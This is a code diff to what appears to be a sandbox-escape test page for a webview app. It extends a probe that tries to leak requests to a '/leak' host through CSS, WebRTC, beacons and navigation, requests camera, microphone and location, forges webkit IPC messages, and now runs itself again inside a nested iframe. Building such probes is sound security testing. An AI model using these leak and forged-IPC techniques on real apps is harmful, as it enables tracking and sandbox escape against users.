@@ -16,6 +16,9 @@ export const escape = (tcp, udp) => {
 <style>@import url(http://${at}/leak?import); body { background: url(http://${at}/leak?css); font: 13px/1.5 monospace; }</style>
 <p id="says">Trying</p>
 <script>
+const itself = [...document.querySelectorAll("link, style, script[type]")].map((part) => part.outerHTML).join("")
+  + "<p id=says>Trying</p><script>" + document.currentScript.textContent + "<" + "/script>";
+const isInside = parent !== top;
 const tried = [];
 let ticks = 0;
 const trying = setInterval(() => { says.textContent = "Trying " + ++ticks }, 100);
@@ -38,6 +41,13 @@ const rtc = (urls) => new Promise((yes) => {
   call.createDataChannel("x");
   call.createOffer().then((offer) => call.setLocalDescription(offer));
   yes();
+});
+const inside = () => new Promise((done) => {
+  addEventListener("message", ({ data }) => data?.tried && done(data.tried));
+  setTimeout(() => done(["never ran"]), 10000);
+  const inner = document.createElement("iframe");
+  inner.srcdoc = "<!doctype html>" + itself;
+  document.body.append(inner);
 });
 (async () => {
   await Promise.all([
@@ -66,13 +76,10 @@ const rtc = (urls) => new Promise((yes) => {
     attempt("camera", () => navigator.mediaDevices.getUserMedia({ video: true })),
     attempt("microphone", () => navigator.mediaDevices.getUserMedia({ audio: true })),
     attempt("location", () => new Promise((yes, no) => navigator.geolocation.getCurrentPosition(yes, no))),
-    attempt("nested WebRTC", () => new Promise((yes, no) => {
-      addEventListener("message", ({ data }) => data?.nested && (data.nested === "undefined" ? no() : yes()));
-      const inner = document.createElement("iframe");
-      inner.srcdoc = "<script>parent.postMessage({ nested: typeof RTCPeerConnection }, '*')<" + "/script>";
-      document.body.append(inner);
-    })),
+    attempt("have WebRTC", async () => typeof RTCPeerConnection !== "undefined"),
   ]);
+  if (isInside) parent.postMessage({ tried }, "*");
+  else tried.push(...(await inside()).map((name) => name + " from a frame inside"));
   navigator.sendBeacon(leak + "beacon", "x");
   try { window.webkit.messageHandlers.ipc.postMessage(forged) } catch {}
   try { window.webkit.messageHandlers.ipc.postMessage('{"call":"ready"}') } catch {}
@@ -95,7 +102,7 @@ const rtc = (urls) => new Promise((yes) => {
   link.target = "_blank";
   document.body.append(link);
   link.click();
-  for (const to of [leak + "navigate", "meh://page/", "meh://pair/", "https://${at}/leak?secure", "tel:123", "about:blank"]) {
+  for (const to of [leak + "navigate", "meh://page/", "meh://pair/", "https://${at}/leak?secure", "tel:123", "about:srcdoc", "about:blank"]) {
     location.href = to;
     await sleep(150);
   }
